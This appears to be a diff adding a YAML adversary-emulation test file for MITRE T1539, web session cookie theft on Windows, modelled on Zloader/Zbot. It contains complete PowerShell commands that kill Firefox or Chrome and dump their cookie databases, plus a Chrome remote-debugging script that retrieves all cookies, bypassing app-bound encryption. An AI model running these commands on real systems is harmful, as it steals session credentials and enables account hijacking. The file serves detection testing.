@@ -1,0 +1,91 @@
+technique_id: T1539
+name: Steal Web Session Cookie
+platform: windows
+tests:
+- name: Steal Firefox Cookies (Windows)
+  description: "This test queries Firefox's cookies.sqlite database to steal the cookie\
+    \ data contained within it, similar to Zloader/Zbot's cookie theft function. \n\
+    Note: If Firefox is running, the process will be killed to ensure that the DB\
+    \ file isn't locked. \nSee https://www.malwarebytes.com/resources/files/2020/05/the-silent-night-zloader-zbot_final.pdf."
+  command: 'stop-process -name "firefox" -force -erroraction silentlycontinue
+
+    $CookieDBLocation = get-childitem -path "$env:appdata\Mozilla\Firefox\Profiles\*\cookies.sqlite"
+
+    "select host, name, value, path, expiry, isSecure, isHttpOnly, sameSite from [moz_cookies];"
+    | cmd /c #{sqlite3_path} "$CookieDBLocation" | out-file -filepath "#{output_file}"
+
+    '
+  cleanup: 'remove-item #{output_file} -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    sqlite3_path:
+      description: Path to sqlite3
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\sqlite-tools-win32-x86-3380200\sqlite3.exe
+    output_file:
+      description: Filepath to output cookies
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1539FirefoxCookies.txt
+- name: Steal Chrome Cookies (Windows)
+  description: "This test queries Chrome's SQLite database to steal the encrypted\
+    \ cookie data, designed to function similarly to Zloader/Zbot's cookie theft function.\
+    \ \nOnce an adversary obtains the encrypted cookie info, they could go on to decrypt\
+    \ the encrypted value, potentially allowing for session theft. \nNote: If Chrome\
+    \ is running, the process will be killed to ensure that the DB file isn't locked.\
+    \ \nSee https://www.malwarebytes.com/resources/files/2020/05/the-silent-night-zloader-zbot_final.pdf."
+  command: 'stop-process -name "chrome" -force -erroraction silentlycontinue
+
+    "select host_key, name, encrypted_value, path, expires_utc, is_secure, is_httponly
+    from [Cookies];" | cmd /c #{sqlite3_path} "#{cookie_db}" | out-file -filepath
+    "#{output_file}"
+
+    '
+  cleanup: 'remove-item #{output_file}
+
+    '
+  input_arguments:
+    cookie_db:
+      description: Filepath for Chrome cookies database
+      type: string
+      default: $env:localappdata\Google\Chrome\User Data\Default\Network\Cookies
+    sqlite3_path:
+      description: Path to sqlite3
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\sqlite-tools-win32-x86-3380200\sqlite3.exe
+    output_file:
+      description: Filepath to output cookies
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1539ChromeCookies.txt
+- name: Steal Chrome v127+ cookies via Remote Debugging (Windows)
+  description: 'Chrome v127+ uses app-bound encryption to protect cookies. This test
+    bypasses that protection to obtain the cookies. If successful, the test outputs
+    cookie values to the console.
+
+    Note: Will stop any instances of Chrome already running
+
+    Adapted from https://embracethered.com/blog/posts/2024/cookie-theft-in-2024-and-what-todo'
+  command: "$devToolsPort = 9222\n$testUrl = \"https://www.google.com\"\nstop-process\
+    \ -name \"chrome\" -force -erroraction silentlycontinue\n$chromeProcess = Start-Process\
+    \ \"chrome.exe\" \"$testUrl --remote-debugging-port=$devToolsPort --profile-directory=Default\"\
+    \ -PassThru\nStart-Sleep 10\n$jsonResponse = Invoke-WebRequest \"http://localhost:$devToolsPort/json\"\
+    \ -UseBasicParsing\n$devToolsPages = ConvertFrom-Json $jsonResponse.Content\n\
+    $ws_url = $devToolsPages[0].webSocketDebuggerUrl\n$ws = New-Object System.Net.WebSockets.ClientWebSocket\n\
+    $uri = New-Object System.Uri($ws_url)\n$ws.ConnectAsync($uri, [System.Threading.CancellationToken]::None).Wait()\n\
+    $GET_ALL_COOKIES_REQUEST = '{\"id\": 1, \"method\": \"Network.getAllCookies\"\
+    }'\n$buffer = [System.Text.Encoding]::UTF8.GetBytes($GET_ALL_COOKIES_REQUEST)\n\
+    $segment = New-Object System.ArraySegment[byte] -ArgumentList $buffer, 0, $buffer.Length\n\
+    $ws.SendAsync($segment, [System.Net.WebSockets.WebSocketMessageType]::Text, $true,\
+    \ [System.Threading.CancellationToken]::None).Wait()\n$completeMessage = New-Object\
+    \ System.Text.StringBuilder\ndo {\n    $receivedBuffer = New-Object byte[] 2048\n\
+    \    $receivedSegment = New-Object System.ArraySegment[byte] -ArgumentList $receivedBuffer,\
+    \ 0, $receivedBuffer.Length\n    $result = $ws.ReceiveAsync($receivedSegment,\
+    \ [System.Threading.CancellationToken]::None).Result\n    $receivedString = [System.Text.Encoding]::UTF8.GetString($receivedSegment.Array,\
+    \ $receivedSegment.Offset, $result.Count)\n    $completeMessage.Append($receivedString)\n\
+    } while (-not $result.EndOfMessage)\n$ws.CloseAsync([System.Net.WebSockets.WebSocketCloseStatus]::NormalClosure,\
+    \ \"Closing\", [System.Threading.CancellationToken]::None).Wait()\ntry {\n   \
+    \ $response = ConvertFrom-Json $completeMessage.ToString()\n    $cookies = $response.result.cookies\n\
+    } catch {\n    Write-Host \"Error parsing JSON data.\"\n}\nWrite-Host $cookies\n\
+    Stop-Process $chromeProcess -Force"
+  cleanup: ''
+  input_arguments: {}
